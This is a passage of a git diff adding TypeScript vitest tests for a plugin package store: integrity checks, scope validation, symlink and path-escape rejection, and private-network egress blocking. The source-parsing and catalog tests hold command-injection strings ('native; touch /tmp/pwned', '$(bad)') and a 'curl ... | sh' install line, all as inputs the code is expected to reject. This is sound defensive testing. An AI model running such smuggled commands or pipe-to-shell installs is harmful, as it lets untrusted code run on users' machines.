++      join(staged.profileDirectory, "node_modules", "local-native", "payload.tmp"),
++      "changed executable payload",
++    );
++    await expect(store.verify(staged.domainId, staged.revision, scope)).rejects.toThrow(
++      /integrity|digest/i,
++    );
++  });
++
++  it("rejects a conflicting native runtime hidden in nested package dependencies", async () => {
++    const { source, root, scope } = await fixture();
++    const path = join(source, "package.json");
++    const manifest = JSON.parse(await readFile(path, "utf8"));
++    manifest.dependencies = { complex: "1.0.0" };
++    await writeFile(path, JSON.stringify(manifest));
++    const store = createDshPackageStore({
++      root: join(root, "nested-inventory"),
++      runtimeVersions: { "@deepseek-ai/cordis": "4.1.0", "@deepseek-ai/dsh": "0.2.2-rc.3" },
++      runtimeDependencyRoot: fileURLToPath(new URL("../../dsh-runtime", import.meta.url)),
++      packageCommand: {
++        async run(_args, { cwd }) {
++          const packages = [
++            [
++              join(cwd, "node_modules", "complex"),
++              {
++                name: "complex",
++                version: "1.0.0",
++                dependencies: { "@deepseek-ai/cordis": "4.0.1" },
++              },
++            ],
++            [
++              join(cwd, "node_modules", "complex", "node_modules", "@deepseek-ai", "cordis"),
++              { name: "@deepseek-ai/cordis", version: "4.0.1" },
++            ],
++          ] as const;
++          for (const [directory, raw] of packages) {
++            await mkdir(directory, { recursive: true });
++            await writeFile(join(directory, "package.json"), JSON.stringify(raw));
++          }
++          return { exitCode: 0, stdout: "", stderr: "" };
++        },
++      },
++    });
++    await expect(store.prepare({ source, scope })).rejects.toThrow(/runtime|peer|version/i);
++    expect(await store.list(scope)).toEqual([]);
++  });
++
++  it("retains domain data on uninstall unless explicitly requested", async () => {
++    const { source, scope, store } = await fixture();
++    const staged = await store.prepare({ source, scope });
++    const record = (await store.list(scope))[0]!;
++    await mkdir(record.dataDirectory, { recursive: true });
++    await writeFile(join(record.dataDirectory, "memory.json"), '{"value":1}');
++    await store.uninstall(staged.domainId, scope);
++    expect(await store.list(scope)).toEqual([]);
++    await expect(access(join(record.dataDirectory, "memory.json"))).resolves.toBeUndefined();
++  });
++
++  it("rejects mutable Git and missing HTTPS integrity before invoking installation", async () => {
++    const { scope, store } = await fixture();
++    for (const source of [
++      "github:owner/repo",
++      "github:owner/repo#main",
++      "https://example.invalid/plugin.tgz",
++    ]) {
++      await expect(store.prepare({ source, scope })).rejects.toMatchObject({
++        code: source.startsWith("github:") ? "DSH_MUTABLE_SOURCE" : "DSH_INTEGRITY_REQUIRED",
++      });
++    }
++  });
++
++  it("rejects corrupt persisted metadata and foreign revision scope instead of casting JSON", async () => {
++    const { source, scope, store, root } = await fixture();
++    const staged = await store.prepare({ source, scope });
++    const metadataPath = join(
++      root,
++      "inventory",
++      "domains",
++      staged.domainId,
++      "revisions",
++      staged.revision,
++      "revision.json",
++    );
++    const metadata = JSON.parse(await readFile(metadataPath, "utf8"));
++    for (const mutation of [
++      { scope: { ...scope, workspaceIdentity: "remote:foreign" } },
++      { scope: { ...scope, remoteSessionId: "foreign" } },
++      { digest: "not-a-digest" },
++      { manifest: { name: 42 } },
++      { profileDirectory: "/outside" },
++    ]) {
++      await writeFile(metadataPath, JSON.stringify({ ...metadata, ...mutation }));
++      await expect(
++        store.readRevision(staged.domainId, staged.revision, scope),
++      ).rejects.toMatchObject({
++        code: mutation.scope ? "DSH_SCOPE_MISMATCH" : "DSH_INVALID_METADATA",
++      });
++    }
++  });
++
++  it("does not permit a legacy grant to authorize unrestricted native execution", async () => {
++    const { source, scope, store } = await fixture();
++    const staged = await store.prepare({ source, scope });
++    const legacy = { ...grant(staged), filesystem: "unrestricted" };
++    delete (legacy as Partial<DshDomainGrant>).executionMode;
++    await expect(
++      store.authorize(staged.domainId, legacy as DshDomainGrant, scope),
++    ).rejects.toMatchObject({ code: "DSH_INVALID_METADATA" });
++    expect(
++      (
++        await store.authorize(
++          staged.domainId,
++          {
++            ...grant(staged),
++            executionMode: "trusted-process",
++            filesystem: "unrestricted",
++            network: true,
++            subprocess: true,
++          },
++          scope,
++        )
++      ).grant?.executionMode,
++    ).toBe("trusted-process");
++  });
++
++  it("configures from immutable stored bytes without reinstallation and preserves old active revision", async () => {
++    const { source, scope, store } = await fixture();
++    const staged = await store.prepare({
++      source,
++      scope,
++      configPatches: [{ set: { enabled: false } }],
++    });
++    await store.authorize(staged.domainId, grant(staged), scope);
++    await store.activate(staged.domainId, staged.revision, scope);
++    await rm(source, { recursive: true });
++    const oldPatch = await readFile(join(staged.profileDirectory, "cordis.patch.yml"), "utf8");
++    const oldCode = await readFile(
++      join(staged.profileDirectory, "node_modules", "local-native", "index.js"),
++      "utf8",
++    );
++    const configured = await store.configure(staged.domainId, [{ set: { enabled: true } }], scope);
++    expect(configured.state).toBe("awaiting-trust");
++    expect(configured.digest).not.toBe(staged.digest);
++    expect(configured.provenance).toMatchObject({
++      configuredFrom: staged.revision,
++      source: { kind: "directory" },
++    });
++    expect(
++      await readFile(
++        join(configured.profileDirectory, "node_modules", "local-native", "index.js"),
++        "utf8",
++      ),
++    ).toBe(oldCode);
++    expect(await readFile(join(staged.profileDirectory, "cordis.patch.yml"), "utf8")).toBe(
++      oldPatch,
++    );
++    expect(await readFile(join(configured.profileDirectory, "cordis.patch.yml"), "utf8")).toBe(
++      oldPatch,
++    );
++    expect(
++      JSON.parse(
++        await readFile(join(configured.profileDirectory, ".xbuild-host-overlay.json"), "utf8"),
++      ),
++    ).toEqual([{ set: { enabled: true } }]);
++    expect((await store.list(scope))[0]?.activeRevision).toBe(staged.revision);
++    await writeFile(
++      join(configured.profileDirectory, "node_modules", "local-native", "index.js"),
++      "changed",
++    );
++    expect(
++      await readFile(
++        join(staged.profileDirectory, "node_modules", "local-native", "index.js"),
++        "utf8",
++      ),
++    ).toBe(oldCode);
++    expect(await store.verify(staged.domainId, staged.revision, scope)).toMatchObject({
++      digest: staged.digest,
++    });
++  });
++
++  it("updates from original source and accumulated configuration provenance", async () => {
++    const { source, scope, store } = await fixture();
++    const staged = await store.prepare({ source, scope, configPatches: [{ set: { first: 1 } }] });
++    const configured = await store.configure(staged.domainId, [{ set: { second: 2 } }], scope);
++    const updated = await store.update(staged.domainId, scope);
++    expect(updated.revision).not.toBe(configured.revision);
++    expect(updated.source).toEqual(staged.source);
++    expect(updated.provenance.configPatches).toEqual([
++      { set: { first: 1 } },
++      { set: { second: 2 } },
++    ]);
++  });
++
++  it("rejects redirected domain directories before opening another owner's operation lock", async () => {
++    const { source, scope, store, root } = await fixture();
++    const staged = await store.prepare({ source, scope });
++    const domain = join(root, "inventory", "domains", staged.domainId);
++    await rename(domain, `${domain}-original`);
++    const outside = join(root, "foreign");
++    await mkdir(outside);
++    await writeFile(join(outside, ".operation-lock"), "foreign-owner-lock");
++    await symlink(outside, domain, "dir");
++    await expect(store.authorize(staged.domainId, grant(staged), scope)).rejects.toMatchObject({
++      code: "DSH_INVALID_METADATA",
++    });
++    expect(await readFile(join(outside, ".operation-lock"), "utf8")).toBe("foreign-owner-lock");
++  });
++
++  it("rejects deeply nested configuration before persisting a new revision", async () => {
++    const { source, scope, store } = await fixture();
++    const staged = await store.prepare({ source, scope });
++    let patch: import("../src/dsh-plugins/contract.js").DshData = true;
++    for (let depth = 0; depth < 80; depth++) patch = { nested: patch };
++    await expect(store.configure(staged.domainId, [patch], scope)).rejects.toMatchObject({
++      code: "DSH_INVALID_METADATA",
++    });
++    expect((await store.list(scope))[0]?.revisions).toEqual([staged.revision]);
++  });
++
++  it("preserves arbitrary imported Profile metadata and YAML bytes while appending Host overlay", async () => {
++    const { source, scope, store } = await fixture();
++    const path = join(source, "package.json");
++    const manifest = JSON.parse(await readFile(path, "utf8"));
++    manifest.dsh = {
++      profile: { bundles: [], custom: { ordered: ["a", "b"] }, startup: "original" },
++    };
++    await writeFile(path, JSON.stringify(manifest));
++    const originalPatch = await readFile(join(source, "cordis.patch.yml"), "utf8");
++    const staged = await store.prepare({
++      source,
++      scope,
++      configPatches: [{ id: "native", config: { first: 1 } }],
++    });
++    const hostManifest = JSON.parse(
++      await readFile(join(staged.profileDirectory, "package.json"), "utf8"),
++    );
++    expect(hostManifest.dsh.profile).toEqual(manifest.dsh.profile);
++    const configured = await store.configure(
++      staged.domainId,
++      [{ id: "native", config: { second: 2 } }],
++      scope,
++    );
++    expect(await readFile(join(configured.profileDirectory, "cordis.patch.yml"), "utf8")).toBe(
++      originalPatch,
++    );
++    expect(
++      await readFile(
++        join(configured.profileDirectory, "node_modules", "local-native", "package.json"),
++        "utf8",
++      ),
++    ).toBe(JSON.stringify(manifest));
++    expect(
++      JSON.parse(
++        await readFile(join(configured.profileDirectory, ".xbuild-host-overlay.json"), "utf8"),
++      ),
++    ).toEqual([
++      { id: "native", config: { first: 1 } },
++      { id: "native", config: { second: 2 } },
++    ]);
++  });
++});
+diff --git a/apps/zcode-cli/packages/adapters/tests/dsh-packages.test.ts b/apps/zcode-cli/packages/adapters/tests/dsh-packages.test.ts
+new file mode 100644
+index 00000000..bd8536c2
+--- /dev/null
++++ b/apps/zcode-cli/packages/adapters/tests/dsh-packages.test.ts
+@@ -0,0 +1,142 @@
++import { describe, expect, it } from "vitest";
++import { parseDshCatalog, parseDshManifest, parseDshSource } from "../src/dsh-plugins/index.js";
++
++describe("native DSH package admission", () => {
++  it("preserves scoped identity, raw metadata and ordered Bundle/Profile declarations", () => {
++    const raw = {
++      name: "@example/native",
++      version: "1.2.3",
++      main: "lib/index.js",
++      exports: { ".": { import: "./lib/index.js" }, "./client": "./client/client.js" },
++      author: { name: "Example", url: "https://example.invalid" },
++      license: "MIT",
++      dsh: {
++        bundle: { patch: ["./first.yml", "./second.yml"] },
++        profile: { bundles: ["base", "native"] },
++        client: { inject: ["ui-settings"] },
++      },
++      peerDependencies: { "@deepseek-ai/cordis": "~4.1.0" },
++      scripts: { prepare: "node build.mjs" },
++    };
++    const manifest = parseDshManifest(raw);
++    expect(manifest.name).toBe("@example/native");
++    expect(manifest.bundlePatches).toEqual(["./first.yml", "./second.yml"]);
++    expect(manifest.profileBundles).toEqual(["base", "native"]);
++    expect(manifest.clientEntry).toBe("./client/client.js");
++    expect(manifest.raw).toEqual(raw);
++    expect(manifest.scripts.prepare).toBe("node build.mjs");
++  });
++
++  it("rejects executable entries or patches escaping the original package", () => {
++    for (const field of [
++      { main: "../outside.js" },
++      { exports: { "./client": "/outside.js" } },
++      { dsh: { bundle: { patch: "../../secret.yml" } } },
++      { dsh: { bundle: { patch: "..\\outside.yml" } } },
++    ]) {
++      expect(() => parseDshManifest({ name: "native", version: "1.0.0", ...field })).toThrow();
++    }
++  });
++
++  it("rejects malformed DSH metadata rather than silently dropping declared capabilities", () => {
++    for (const dsh of [
++      true,
++      { bundle: { patch: 4 } },
++      { profile: { bundles: "base" } },
++      { client: { inject: [42] } },
++    ]) {
++      expect(() =>
++        parseDshManifest({ name: "native", version: "1.0.0", main: "index.js", dsh }),
++      ).toThrow();
++    }
++  });
++
++  it("parses npm and GitHub specs without evaluating command text", () => {
++    expect(parseDshSource("@scope/plugin@1.2.3")).toEqual({
++      kind: "npm",
++      packageName: "@scope/plugin",
++      spec: "@scope/plugin@1.2.3",
++    });
++    expect(parseDshSource("github:owner/repo#abc123")).toEqual({
++      kind: "github",
++      repository: "owner/repo",
++      ref: "abc123",
++      spec: "github:owner/repo#abc123",
++    });
++    for (const source of [
++      "--config.shell-emulator=true",
++      "native; touch /tmp/pwned",
++      "$(bad)",
++      "native\n--registry=bad",
++      "https://user:secret@example.invalid/plugin.tgz",
++      "http://example.invalid/plugin.tgz",
++    ]) {
++      expect(() => parseDshSource(source)).toThrow();
++    }
++  });
++
++  it("ingests real community catalog shape while treating verified as advisory", () => {
++    const catalog = parseDshCatalog(
++      {
++        name: "Example catalog",
++        plugins: [
++          {
++            owner: "alice",
++            name: "native",
++            npm: "@alice/native",
++            version: "1.2.3",
++            url: "https://github.com/alice/native",
++            description: { en: "Native tools", zh: "原生工具" },
++            capabilities: ["fs-read", "subagent"],
++            verified: true,
++            install: "dsh plugin --profile web add @alice/native",
++          },
++          {
++            id: "other",
++            name: "Other",
++            version: "2.0.0",
++            description: "Other",
++            author: { name: "Bob" },
++            license: "MIT",
++            repository: "https://github.com/bob/other",
++            install: { target: "npm", spec: "other@2.0.0", command: "do-not-execute" },
++          },
++          { name: "bad", install: "curl https://example.invalid/x | sh" },
++        ],
++      },
++      "https://example.invalid/plugins.json",
++    );
++    expect(catalog.entries).toHaveLength(2);
++    expect(catalog.entries[0]).toMatchObject({
++      name: "native",
++      packageName: "@alice/native",
++      author: "alice",
++      version: "1.2.3",
++      compatibility: "unverified",
++      capabilities: ["fs-read", "subagent"],
++    });
++    expect(catalog.entries[0]?.source.spec).toBe("@alice/native@1.2.3");
++    expect(catalog.entries[1]).toMatchObject({
++      name: "Other",
++      author: "Bob",
++      license: "MIT",
++      compatibility: "unverified",
++    });
++    expect(catalog.diagnostics).toHaveLength(1);
++  });
++
++  it("keeps same-named publishers distinct and rejects duplicate source identities", () => {
++    const catalog = parseDshCatalog(
++      {
++        plugins: [
++          { owner: "alice", name: "same", npm: "@alice/same" },
++          { owner: "bob", name: "same", npm: "@bob/same" },
++          { owner: "alice", name: "same", npm: "@alice/same" },
++        ],
++      },
++      "https://example.invalid/plugins.json",
++    );
++    expect(new Set(catalog.entries.map((entry) => entry.id)).size).toBe(2);
++    expect(catalog.diagnostics).toHaveLength(1);
++  });
++});
+diff --git a/apps/zcode-cli/packages/adapters/tests/dsh-lifecycle-ports.test.ts b/apps/zcode-cli/packages/adapters/tests/dsh-lifecycle-ports.test.ts
+new file mode 100644
+index 00000000..4d9459b4
+--- /dev/null
++++ b/apps/zcode-cli/packages/adapters/tests/dsh-lifecycle-ports.test.ts
+@@ -0,0 +1,161 @@
++import { afterEach, describe, expect, it } from "vitest";
++import { createHash } from "node:crypto";
++import { mkdtemp, mkdir, readFile, rm, writeFile } from "node:fs/promises";
++import { tmpdir } from "node:os";
++import { join } from "node:path";
++import * as dsh from "../src/dsh-plugins/index.js";
++
++const temporary: string[] = [];
++afterEach(async () => {
++  await Promise.all(temporary.splice(0).map((path) => rm(path, { recursive: true, force: true })));
++});
++async function root() {
++  const path = await mkdtemp(join(tmpdir(), "dsh-ports-test-"));
++  temporary.push(path);
++  return path;
++}
++
++describe("DSH lifecycle ports", () => {
++  it("persists original catalog metadata and refreshes atomically without deleting installed domains", async () => {
++    expect(dsh.createDshCatalogStore).toBeTypeOf("function");
++    const path = await root();
++    let value = {
++      name: "Original",
++      plugins: [{ npm: "native@1.0.0", custom: { preserve: true } }],
++    };
++    const store = dsh.createDshCatalogStore({
++      root: path,
++      httpsRequest: {
++        async request() {
++          return { bytes: Buffer.from(JSON.stringify(value)) };
++        },
++      },
++    });
++    const record = await store.add("https://example.invalid/catalog.json");
++    expect(record.original).toEqual(value);
++    expect((await store.load())[0]?.catalog.entries[0]?.source.spec).toBe("native@1.0.0");
++    value = { name: "Updated", plugins: [{ npm: "native@2.0.0", custom: { preserve: false } }] };
++    expect((await store.refresh(record.catalog.id)).catalog.name).toBe("Updated");
++    await mkdir(join(path, "domains", "existing"), { recursive: true });
++    await writeFile(join(path, "domains", "existing", "keep"), "original");
++    await store.remove(record.catalog.id);
++    expect(await store.load()).toEqual([]);
++    expect(await readFile(join(path, "domains", "existing", "keep"), "utf8")).toBe("original");
++  });
++
++  it("verifies HTTPS archive bytes before installation and retains declared integrity", async () => {
++    const path = await root();
++    const bytes = Buffer.from("opaque tarball fixture bytes");
++    const integrity = `sha512-${createHash("sha512").update(bytes).digest("base64")}`;
++    let requests = 0;
++    const store = dsh.createDshPackageStore({
++      root: join(path, "inventory"),
++      runtimeVersions: {},
++      httpsRequest: {
++        async request() {
++          requests++;
++          return { bytes };
++        },
++      },
++      packageCommand: {
++        async run(args, { cwd }) {
++          expect(args).toContain("--ignore-scripts");
++          const archive = args[args.length - 1]!;
++          expect(await readFile(archive.slice("file:".length))).toEqual(bytes);
++          await writeFile(
++            join(cwd, "package.json"),
++            JSON.stringify({ dependencies: { native: "1.0.0" } }),
++          );
++          await mkdir(join(cwd, "node_modules", "native"), { recursive: true });
++          await writeFile(
++            join(cwd, "node_modules", "native", "package.json"),
++            JSON.stringify({ name: "native", version: "1.0.0", main: "index.js" }),
++          );
++          await writeFile(
++            join(cwd, "node_modules", "native", "index.js"),
++            "export function apply() {}",
++          );
++          return { exitCode: 0, stdout: "", stderr: "" };
++        },
++      },
++    });
++    const source = {
++      kind: "https",
++      spec: "https://example.invalid/plugin.tgz",
++      integrity,
++    } as const;
++    const staged = await store.prepare({ source, scope: { workspacePath: path } });
++    expect(staged.source).toEqual(source);
++    expect(staged.dependencyInventory).toContainEqual({
++      name: "native",
++      version: "1.0.0",
++      integrity,
++    });
++    await expect(
++      store.prepare({
++        source: { ...source, integrity: `sha512-${Buffer.alloc(64).toString("base64")}` },
++        scope: { workspacePath: path },
++      }),
++    ).rejects.toMatchObject({ code: "DSH_INTEGRITY_MISMATCH" });
++    expect(requests).toBe(2);
++  });
++
++  it("uses only explicit executable and sanitized environment with argument-array execution", async () => {
++    expect(dsh.createDshPackageCommand).toBeTypeOf("function");
++    const path = await root();
++    const command = dsh.createDshPackageCommand({
++      executable: process.execPath,
++      prefixArgs: [
++        "-e",
++        "process.stdout.write(JSON.stringify({argv:process.argv.slice(1),env:process.env}))",
++        "--",
++      ],
++    });
++    const result = await command.run(["literal;not-a-shell", "$(not-expanded)"], { cwd: path });
++    const actual = JSON.parse(result.stdout);
++    expect(actual.argv).toEqual(["literal;not-a-shell", "$(not-expanded)"]);
++    expect(actual.env.NODE_OPTIONS).toBeUndefined();
++    expect(actual.env.npm_config_registry).toBeUndefined();
++    expect(actual.env.PATH).toBeUndefined();
++    expect(result.exitCode).toBe(0);
++  });
++
++  it("terminates command execution on cancellation or bounded output overflow", async () => {
++    expect(dsh.createDshPackageCommand).toBeTypeOf("function");
++    const path = await root();
++    const noisy = dsh.createDshPackageCommand({
++      executable: process.execPath,
++      prefixArgs: ["-e", "process.stdout.write('x'.repeat(4096))"],
++      maxOutputBytes: 64,
++    });
++    await expect(noisy.run([], { cwd: path })).rejects.toMatchObject({ code: "DSH_COMMAND_LIMIT" });
++    const controller = new AbortController();
++    const long = dsh.createDshPackageCommand({
++      executable: process.execPath,
++      prefixArgs: ["-e", "setInterval(()=>{},1000)"],
++    });
++    const pending = long.run([], { cwd: path, signal: controller.signal });
++    controller.abort();
++    await expect(pending).rejects.toMatchObject({ code: "DSH_COMMAND_CANCELLED" });
++  });
++
++  it("keeps the last catalog after malformed refresh and loads it after store reconstruction", async () => {
++    const path = await root();
++    let content: unknown = { plugins: [{ npm: "native@1.0.0" }] };
++    const options = {
++      root: path,
++      httpsRequest: {
++        async request() {
++          return { bytes: Buffer.from(JSON.stringify(content)) };
++        },
++      },
++    };
++    const store = dsh.createDshCatalogStore(options);
++    const initial = await store.add("https://example.invalid/catalog.json");
++    content = { plugins: "not-an-array" };
++    await expect(store.refresh(initial.catalog.id)).rejects.toThrow();
++    expect(
++      (await dsh.createDshCatalogStore(options).load())[0]?.catalog.entries[0]?.source.spec,
++    ).toBe("native@1.0.0");
++  });
++});
+diff --git a/apps/zcode-cli/packages/adapters/tests/dsh-review-regressions.test.ts b/apps/zcode-cli/packages/adapters/tests/dsh-review-regressions.test.ts
+new file mode 100644
+index 00000000..6b72979e
+--- /dev/null
++++ b/apps/zcode-cli/packages/adapters/tests/dsh-review-regressions.test.ts
+@@ -0,0 +1,329 @@
++import { afterEach, describe, expect, it, vi } from "vitest";
++import { mkdir, mkdtemp, readFile, rm, writeFile } from "node:fs/promises";
++import { tmpdir } from "node:os";
++import { join } from "node:path";
++import { createNodeHttpClientAdapter } from "../src/http/index.js";
++import * as dsh from "../src/dsh-plugins/index.js";
++
++const temporary: string[] = [];
++afterEach(async () => {
++  vi.unstubAllGlobals();
++  await Promise.all(temporary.splice(0).map((path) => rm(path, { recursive: true, force: true })));
++});
++async function root() {
++  const path = await mkdtemp(join(tmpdir(), "dsh-review-test-"));
++  temporary.push(path);
++  return path;
++}
++async function packageAt(path: string, manifest: Record<string, unknown>) {
++  await mkdir(path, { recursive: true });
++  await writeFile(join(path, "package.json"), JSON.stringify(manifest));
++  await writeFile(join(path, "index.js"), "export function apply() {}");
++}
++async function localFixture() {
++  const path = await root();
++  const source = join(path, "original");
++  await packageAt(source, { name: "native", version: "1.0.0", main: "index.js" });
++  const scope = { workspacePath: path };
++  const store = dsh.createDshPackageStore({ root: join(path, "inventory"), runtimeVersions: {} });
++  return { path, source, scope, store };
++}
++
++describe("DSH package review regressions", () => {
++  it("rejects oversized serialized catalog refresh before replacing readable metadata", async () => {
++    const path = await root();
++    let value: unknown = { name: "Original", plugins: [{ npm: "native@1.0.0" }] };
++    const store = dsh.createDshCatalogStore({
++      root: path,
++      httpsRequest: {
++        async request() {
++          return { bytes: Buffer.from(JSON.stringify(value)) };
++        },
++      },
++    });
++    const initial = await store.add("https://example.invalid/catalog.json");
++    const metadataPath = join(path, "catalogs", `${initial.catalog.id}.json`);
++    const before = await readFile(metadataPath, "utf8");
++    value = {
++      name: "Too wide",
++      plugins: [{ npm: "native@2.0.0" }],
++      largeOriginal: Array.from({ length: 49000 }, () => "x".repeat(77)),
++    };
++    expect(Buffer.byteLength(JSON.stringify(value))).toBeLessThan(4 * 1024 * 1024);
++    expect(Buffer.byteLength(JSON.stringify({ original: value }, null, 2))).toBeGreaterThan(
++      4 * 1024 * 1024,
++    );
++    await expect(store.refresh(initial.catalog.id).then(() => "published")).rejects.toMatchObject({
++      code: "DSH_INVALID_METADATA",
++    });
++    expect(await readFile(metadataPath, "utf8")).toBe(before);
++    expect((await store.load())[0]?.catalog.name).toBe("Original");
++  });
++
++  it("preserves multiline original metadata through validated prepare and reconstruction", async () => {
++    const { path, source, scope, store } = await localFixture();
++    const original = {
++      name: "native",
++      version: "1.0.0",
++      main: "index.js",
++      description: "First line\nSecond line\twith detail",
++      author: { name: "First author\nSecond author" },
++    };
++    await packageAt(source, original);
++    const prepared = await store.prepare({ source, scope });
++    const reloaded = await dsh
++      .createDshPackageStore({
++        root: join(path, "inventory"),
++        runtimeVersions: {},
++      })
++      .readRevision(prepared.domainId, prepared.revision, scope);
++    expect(reloaded.manifest.description).toBe("First line\nSecond line\twith detail");
++    expect(reloaded.manifest.raw).toEqual(original);
++    expect(dsh.dshPreparedRevisionSchema.safeParse(prepared).success).toBe(true);
++  });
++
++  it.each(["prepare", "configure"] as const)(
++    "validates full domain before %s publishes a new revision",
++    async (operation) => {
++      const { path, source, scope, store } = await localFixture();
++      const initial = await store.prepare({ source, scope });
++      const domainPath = join(path, "inventory", "domains", initial.domainId, "domain.json");
++      const record = JSON.parse(await readFile(domainPath, "utf8"));
++      record.revisions = [
++        initial.revision,
++        ...Array.from({ length: 9999 }, (_, index) => `old-${index}`),
++      ];
++      const before = JSON.stringify(record);
++      await writeFile(domainPath, before);
++      await expect(
++        operation === "prepare"
++          ? store.prepare({ source, scope, domainId: initial.domainId })
++          : store.configure(initial.domainId, [{ set: { value: true } }], scope),
++      ).rejects.toMatchObject({ code: "DSH_INVALID_METADATA" });
++      expect(await readFile(domainPath, "utf8")).toBe(before);
++      expect((await store.list(scope))[0]?.preparedRevision).toBe(initial.revision);
++    },
++  );
++
++  it("returns invalid for an oversized JSON array without throwing RangeError", () => {
++    const value = Array(200000).fill(0);
++    expect(dsh.dshDataSchema.safeParse(value).success).toBe(false);
++  });
++
++  it("reports oversized configuration as DSH_INVALID_METADATA without changing the pointer", async () => {
++    const { source, scope, store } = await localFixture();
++    const initial = await store.prepare({ source, scope });
++    await expect(
++      store.configure(initial.domainId, [Array(200000).fill(0)], scope),
++    ).rejects.toMatchObject({ code: "DSH_INVALID_METADATA" });
++    expect((await store.list(scope))[0]?.revisions).toEqual([initial.revision]);
++  });
++
++  it("retains original optionalDependencies as package-manager install input", async () => {
++    const { path, source, scope } = await localFixture();
++    const original = {
++      name: "native",
++      version: "1.0.0",
++      main: "index.js",
++      optionalDependencies: { "optional-helper": "1.0.0", "platform-helper": "2.0.0" },
++    };
++    await packageAt(source, original);
++    const store = dsh.createDshPackageStore({
++      root: join(path, "optional-inventory"),
++      runtimeVersions: {},
++      packageCommand: {
++        async run(_args, { cwd }) {
++          const input = JSON.parse(await readFile(join(cwd, "package.json"), "utf8"));
++          if (input.optionalDependencies?.["optional-helper"] === "1.0.0")
++            await packageAt(join(cwd, "node_modules", "optional-helper"), {
++              name: "optional-helper",
++              version: "1.0.0",
++              main: "index.js",
++            });
++          return { exitCode: 0, stdout: "", stderr: "" };
++        },
++      },
++    });
++    const prepared = await store.prepare({ source, scope });
++    expect(prepared.dependencyInventory).toContainEqual({
++      name: "optional-helper",
++      version: "1.0.0",
++    });
++    const profile = JSON.parse(
++      await readFile(join(prepared.profileDirectory, "package.json"), "utf8"),
++    );
++    expect(profile.optionalDependencies).toEqual(original.optionalDependencies);
++    expect(prepared.manifest.raw).toEqual(original);
++  });
++
++  it.each([
++    {
++      label: "root peer mismatch hidden by unrelated nested version",
++      rootVersion: "1.0.0",
++      peer: "^2.0.0",
++      nestedClient: false,
++      valid: false,
++    },
++    {
++      label: "missing root peer falsely satisfied by unrelated nested copy",
++      rootVersion: undefined,
++      peer: "^2.0.0",
++      nestedClient: false,
++      valid: false,
++    },
++    {
++      label: "valid coexisting nested peer versions",
++      rootVersion: "1.0.0",
++      peer: "^1.0.0",
++      nestedClient: true,
++      valid: true,
++    },
++  ])(
++    "resolves $label from the actual requesting package",
++    async ({ rootVersion, peer, nestedClient, valid }) => {
++      const { path, source, scope } = await localFixture();
++      await packageAt(source, {
++        name: "native",
++        version: "1.0.0",
++        main: "index.js",
++        dependencies: { "aa-client": "1.0.0", "zz-other": "1.0.0" },
++      });
++      const store = dsh.createDshPackageStore({
++        root: join(path, "peer-inventory"),
++        runtimeVersions: {},
++        packageCommand: {
++          async run(_args, { cwd }) {
++            const modules = join(cwd, "node_modules");
++            await packageAt(join(modules, "aa-client"), {
++              name: "aa-client",
++              version: "1.0.0",
++              main: "index.js",
++              peerDependencies: { helper: peer },
++            });
++            await packageAt(join(modules, "zz-other"), {
++              name: "zz-other",
++              version: "1.0.0",
++              main: "index.js",
++            });
++            await packageAt(join(modules, "zz-other", "node_modules", "helper"), {
++              name: "helper",
++              version: "2.0.0",
++              main: "index.js",
++            });
++            if (rootVersion)
++              await packageAt(join(modules, "helper"), {
++                name: "helper",
++                version: rootVersion,
++                main: "index.js",
++              });
++            if (nestedClient) {
++              await packageAt(join(modules, "zz-other", "node_modules", "nested-client"), {
++                name: "nested-client",
++                version: "1.0.0",
++                main: "index.js",
++                peerDependencies: { helper: "^2.0.0" },
++              });
++            }
++            return { exitCode: 0, stdout: "", stderr: "" };
++          },
++        },
++      });
++      const prepare = store.prepare({ source, scope });
++      if (valid) {
++        expect(
++          (await prepare).dependencyInventory.filter((item) => item.name === "helper"),
++        ).toEqual([
++          { name: "helper", version: "1.0.0" },
++          { name: "helper", version: "2.0.0" },
++        ]);
++      } else {
++        await expect(prepare).rejects.toThrow(/peer.*helper/i);
++        expect(await store.list(scope)).toEqual([]);
++      }
++    },
++  );
++
++  it("does not treat a runtime version declaration as an available runtime dependency", async () => {
++    const { path, source, scope } = await localFixture();
++    await packageAt(source, {
++      name: "native",
++      version: "1.0.0",
++      main: "index.js",
++      peerDependencies: { "missing-runtime": "^1.0.0" },
++    });
++    const store = dsh.createDshPackageStore({
++      root: join(path, "phantom-inventory"),
++      runtimeVersions: { "missing-runtime": "1.0.0" },
++    });
++    await expect(store.prepare({ source, scope })).rejects.toThrow(/missing-runtime.*missing/i);
++    expect(await store.list(scope)).toEqual([]);
++  });
++
++  it.each(["available", "missing", "wrong-version"] as const)(
++    "checks the actual explicit runtime fallback is %s",
++    async (scenario) => {
++      const { path, source, scope } = await localFixture();
++      const runtimeDependencyRoot = join(path, "runtime");
++      await packageAt(runtimeDependencyRoot, { name: "runtime", version: "1.0.0" });
++      if (scenario !== "missing")
++        await packageAt(join(runtimeDependencyRoot, "node_modules", "native-runtime"), {
++          name: "native-runtime",
++          version: scenario === "available" ? "1.0.0" : "2.0.0",
++          main: "index.js",
++        });
++      await packageAt(source, {
++        name: "native",
++        version: "1.0.0",
++        main: "index.js",
++        peerDependencies: { "native-runtime": "^1.0.0" },
++      });
++      const store = dsh.createDshPackageStore({
++        root: join(path, "fallback-inventory"),
++        runtimeVersions: { "native-runtime": "1.0.0" },
++        runtimeDependencyRoot,
++      });
++      if (scenario === "available") {
++        expect((await store.prepare({ source, scope })).manifest.name).toBe("native");
++      } else {
++        await expect(store.prepare({ source, scope }).then(() => "published")).rejects.toThrow(
++          /native-runtime|runtime/i,
++        );
++        expect(await store.list(scope)).toEqual([]);
++      }
++    },
++  );
++
++  it.each(["https://100.64.0.1/source", "https://198.18.0.1/source"])(
++    "blocks non-public literal %s through actual HTTP egress",
++    async (url) => {
++      vi.stubGlobal("fetch", async () => new Response("unsafe response"));
++      const request = dsh.createDshHttpsRequest();
++      await expect(request.request(url, { maxBytes: 1024, timeoutMs: 100 })).rejects.toMatchObject({
++        code: "DSH_HTTP_FAILED",
++        cause: { code: "egress_blocked" },
++      });
++    },
++  );
++
++  it.each(["private DNS", "DNS rebinding"])(
++    "blocks %s at the real resolution boundary without private connection",
++    async (scenario) => {
++      vi.stubGlobal("fetch", async () => new Response("unsafe response"));
++      let lookups = 0;
++      const httpClient = createNodeHttpClientAdapter({
++        env: {},
++        dnsLookup: async () => [
++          {
++            address:
++              scenario === "DNS rebinding" && ++lookups === 1 ? "93.184.216.34" : "127.0.0.1",
++            family: 4,
++          },
++        ],
++      });
++      const request = dsh.createDshHttpsRequest({ httpClient });
++      await expect(
